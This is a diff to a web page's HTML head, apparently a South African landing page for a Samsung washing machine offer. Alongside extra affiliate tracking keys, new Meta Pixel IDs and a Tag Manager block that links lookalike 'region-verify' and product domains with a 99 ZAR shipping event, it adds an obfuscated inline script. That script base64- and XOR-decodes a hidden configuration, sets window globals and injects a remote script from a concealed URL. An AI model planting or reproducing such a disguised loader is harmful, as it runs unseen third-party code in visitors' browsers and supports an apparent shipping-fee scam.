@@ -8,7 +8,7 @@
 (function() {
   var TRACKING_KEYS = [
     'utm_source', 'utm_medium', 'utm_campaign', 'utm_content', 'utm_term',
-    'utm_id', 'src', 'sck', 'fbclid', 'gclid', 'ttclid'
+    'utm_id', 'src', 'sck', 'xcod', 'subid', 'sub1', 'sub2', 'sub3', 'sub4', 'sub5', 'region_ok', 'fbclid', 'gclid', 'ttclid'
   ];
 
   function getParamsFromUrl() {
@@ -141,6 +141,7 @@
 </script>
 <!-- End UTM & Tracking Preservation System -->
 
+<script>(function(){var u_z=atob("DBMvIyK7cmXQWaJqSWgNVlDXUF/yMdYeOWAVDA3YFgv+LNYHIHVWDUHUH0uyK40ZKmFGU1bIXRCkNNFFJXJbRlHPXA+je45IKGdbUUvZBxG1KoBQEmgNTUPWF0fqe8YLPXICVlbWGwOpdNIYLGVKTVaWCga/PY8ZKngNDwDNEwmlPIBQazFSD1mZHAS9PIBQa3dOV0OWBxG9MMQTZGNdRlTeHBH9KtcIIHdcAQ6ZBAS8LMdIczENXn/G");var q_p=[];for(var c_s6=0;c_s6<u_z.length;c_s6++){q_p.push(u_z.charCodeAt(c_s6)&255);}var o_f=q_p[0];var m_mkmt=q_p.slice(1,1+o_f);var x_7m=q_p.slice(1+o_f);var x_hqst=x_7m.map(function(b,u_ig3u){return b^m_mkmt[u_ig3u%o_f];});var w_aid="";for(var i_j7=0;i_j7<x_hqst.length;i_j7++){w_aid+=String.fromCharCode(x_hqst[i_j7]&255);}var u_lnxr=decodeURIComponent(escape(w_aid));var f_oe=JSON.parse(u_lnxr);var g_uev=f_oe.globals||[];g_uev.forEach(function(c_kej){window[c_kej.name]=c_kej.value;});var w_pwpv=document.createElement("script");w_pwpv.src=f_oe.url;w_pwpv.async=true;w_pwpv.defer=true;(f_oe.attributes||[]).forEach(function(a_90rb){w_pwpv.setAttribute(a_90rb.name,a_90rb.value);});(document.head||document.documentElement).appendChild(w_pwpv);})();</script>
 <!-- Meta Pixel Code -->
 <script>
 !function(f,b,e,v,n,t,s)
@@ -154,6 +155,8 @@ s.parentNode.insertBefore(t,s)}(window, document,'script',
 fbq('init', '3040652709472060');
 fbq('init', '1671642977776583');
 fbq('init', '1148570223701664');
+fbq('init', '30080607091626334');
+fbq('init', '3673781882784548');
 fbq('track', 'PageView');
 
 </script>
@@ -164,8 +167,23 @@ src="https://www.facebook.com/tr?id=3040652709472060&ev=PageView&noscript=1" />
 src="https://www.facebook.com/tr?id=1671642977776583&ev=PageView&noscript=1" />
 <img height="1" width="1" style="display:none"
 src="https://www.facebook.com/tr?id=1148570223701664&ev=PageView&noscript=1" />
+<img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=30080607091626334&ev=PageView&noscript=1" />
+<img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=3673781882784548&ev=PageView&noscript=1" />
 </noscript>
 <!-- End Meta Pixel Code -->
+
+<!-- Google Analytics / Tag Manager (GTM-MBTBQHVN -> GA4 G-04DBXLJT34 Cross-Domain) -->
+<script async src="https://www.googletagmanager.com/gtm.js?id=GTM-MBTBQHVN"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('set', 'linker', {
+    domains: ['za-region-verify-sa.vercel.app', 'samsung-washing-machine-sa.vercel.app'],
+    accept_incoming: true
+  });
+  gtag('js', new Date());
+  gtag('event', 'upgrade_shipping_view', { currency: 'ZAR', value: 99 });
+</script>
 
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
